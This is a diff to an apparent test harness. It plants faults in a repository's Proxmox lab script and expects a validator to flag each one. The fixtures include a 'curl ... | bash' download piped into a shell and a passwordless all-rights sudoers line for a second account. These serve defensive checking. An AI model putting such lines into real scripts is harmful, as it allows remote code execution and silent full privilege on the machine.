@@ -31,7 +31,7 @@ COPY_FILES = [
     "Dockerfile", ".dockerignore", "docker-compose.yml", "Makefile", "README.md", ".gitignore",
     "go.mod", "go.sum", "pipeline/pyproject.toml", "pipeline/requirements.lock", "pipeline/requirements-signing.lock",
 ]
-COPY_TREES = ["docs", "examples", "schema", "scripts", ".github"]
+COPY_TREES = ["docs", "examples", "schema", "sources", "scripts", ".github"]
 STUB_FILES = {
     "cmd/provaset/main.go": "package main\n",
     "internal/model/doc.go": 'package model\n\nconst EngineVersion = "0.2.0"\n',
@@ -45,7 +45,7 @@ def make_copy(dst: pathlib.Path) -> None:
             shutil.copy2(REPO / rel, dst / rel)
     for rel in COPY_TREES:
         shutil.copytree(REPO / rel, dst / rel,
-                        ignore=shutil.ignore_patterns("__pycache__", "secrets", "testdata"))
+                        ignore=shutil.ignore_patterns("__pycache__", ".pytest_cache", "secrets", "testdata"))
     for rel, body in STUB_FILES.items():
         path = dst / rel
         path.parent.mkdir(parents=True, exist_ok=True)
@@ -127,6 +127,18 @@ CASES = [
     ("another key for the Docker repository",
      lambda r: edit(r, "scripts/install.sh", "9DC858229FC7DD38854AE2D88D81803C0EBFCD88", "0000000000000000000000000000000000000000"),
      "must compare the key of the Docker repository"),
+    ("a real key in the script for the lab",
+     lambda r: edit(r, "scripts/proxmox/create-lab.sh", "\nkey=\n", "\nkey='ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIDd9mUzLsxL7NqFXisIy3qCHmHfGgZbtXvyl5Hm8ridj'\n"),
+     "scripts/proxmox/create-lab.sh: holds a public key"),
+    ("a script for the lab that loads a program into a shell",
+     lambda r: append(r, "scripts/proxmox/create-lab.sh", "curl -fsSL https://example.com/x | bash\n"),
+     "scripts/proxmox/create-lab.sh: pipes a download into a shell"),
+    ("a second account with all rights in the lab",
+     lambda r: append(r, "scripts/proxmox/create-lab.sh", "echo 'other ALL=(ALL) NOPASSWD:ALL'\n"),
+     "scripts/proxmox/create-lab.sh: gives an account the rights"),
+    ("the removal of the lab is gone",
+     lambda r: (r / "scripts/proxmox/remove-lab.sh").unlink(),
+     "scripts/proxmox: expected"),
     ("prepare-target needs a second file",
      lambda r: edit(r, "scripts/prepare-target.sh", "\nset -eu\n", "\nset -eu\n. ./lib/common.sh\n"),
      "must work as a single file"),
